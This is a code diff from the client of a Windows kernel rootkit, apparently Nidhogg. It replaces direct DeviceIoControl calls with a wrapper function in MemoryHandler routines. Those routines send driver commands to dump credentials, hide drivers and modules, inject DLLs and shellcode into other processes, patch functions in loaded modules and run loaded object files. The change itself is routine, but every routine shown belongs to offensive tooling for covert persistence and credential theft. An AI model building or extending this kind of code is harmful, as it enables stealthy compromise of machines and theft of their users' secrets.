@@ -346,7 +346,7 @@ CredentialsInformation MemoryHandler::DumpCredentials() {
 	bool error = false;
 
 	// Generating general structure size.
-	if (!DeviceIoControl(*hNidhogg.get(), 
+	if (!NidhoggDeviceControl(*hNidhogg.get(),
 		IOCTL_DUMP_CREDENTIALS,
 		nullptr, 
 		0, 
@@ -402,7 +402,7 @@ CredentialsInformation MemoryHandler::DumpCredentials() {
 	}
 
 	// Getting credentials size.
-	if (!DeviceIoControl(*hNidhogg.get(), 
+	if (!NidhoggDeviceControl(*hNidhogg.get(),
 		IOCTL_DUMP_CREDENTIALS,
 		&credentialsSize, 
 		sizeof(IoctlCredentialsSize), 
@@ -444,7 +444,7 @@ CredentialsInformation MemoryHandler::DumpCredentials() {
 	}
 
 	// Now getting the credentials.
-	if (!DeviceIoControl(*hNidhogg.get(), 
+	if (!NidhoggDeviceControl(*hNidhogg.get(),
 		IOCTL_DUMP_CREDENTIALS,
 		&credentials, 
 		sizeof(IoctlCredentialsInformation), 
@@ -507,7 +507,7 @@ bool MemoryHandler::HideDriver(_In_ std::wstring driverPath, _In_ bool hide) {
 	driverInfo.DriverName = driverPath.data();
 	driverInfo.Hide = hide;
 
-	return DeviceIoControl(*hNidhogg.get(), 
+	return NidhoggDeviceControl(*hNidhogg.get(),
 		IOCTL_HIDE_UNHIDE_DRIVER, 
 		&driverInfo, 
 		sizeof(driverInfo), 
@@ -541,7 +541,7 @@ bool MemoryHandler::HideModule(_In_ DWORD pid, _In_ std::wstring modulePath, _In
 	moduleInfo.ModuleName = modulePath.data();
 	moduleInfo.Hide = hide;
 
-	return DeviceIoControl(*hNidhogg.get(), 
+	return NidhoggDeviceControl(*hNidhogg.get(),
 		IOCTL_HIDE_RESTORE_MODULE, 
 		&moduleInfo, 
 		sizeof(moduleInfo), 
@@ -580,7 +580,7 @@ bool MemoryHandler::InjectDll(_In_ DWORD pid, _In_ std::string dllPath, _In_ Inj
 	}
 	DWORD returned = 0;
 
-	return DeviceIoControl(*hNidhogg.get(), 
+	return NidhoggDeviceControl(*hNidhogg.get(),
 		IOCTL_INJECT_DLL, 
 		&dllInformation, 
 		sizeof(dllInformation), 
@@ -635,7 +635,7 @@ bool MemoryHandler::InjectShellcode(_In_ DWORD pid, _In_ std::vector<byte> shell
 		}
 	}
 
-	return DeviceIoControl(*hNidhogg.get(), 
+	return NidhoggDeviceControl(*hNidhogg.get(),
 		IOCTL_INJECT_SHELLCODE, 
 		&shellcodeInfo, 
 		sizeof(shellcodeInfo), 
@@ -671,7 +671,7 @@ bool MemoryHandler::PatchModule(_In_ DWORD pid, _In_ std::wstring moduleName, _I
 	patchedModule.FunctionName = functionName.data();
 	patchedModule.Patch = patch.data();
 
-	return DeviceIoControl(*hNidhogg.get(), 
+	return NidhoggDeviceControl(*hNidhogg.get(),
 		IOCTL_PATCH_MODULE, 
 		&patchedModule, 
 		sizeof(patchedModule), 
@@ -745,7 +745,7 @@ bool MemoryHandler::LoadNof(_In_ std::vector<byte> data,
 		coffInfo.ParameterSize = parameter.size();
 	}
 	
-	return DeviceIoControl(*hNidhogg.get(), 
+	return NidhoggDeviceControl(*hNidhogg.get(),
 		IOCTL_EXEC_NOF, 
 		&coffInfo, 
 		sizeof(coffInfo), 
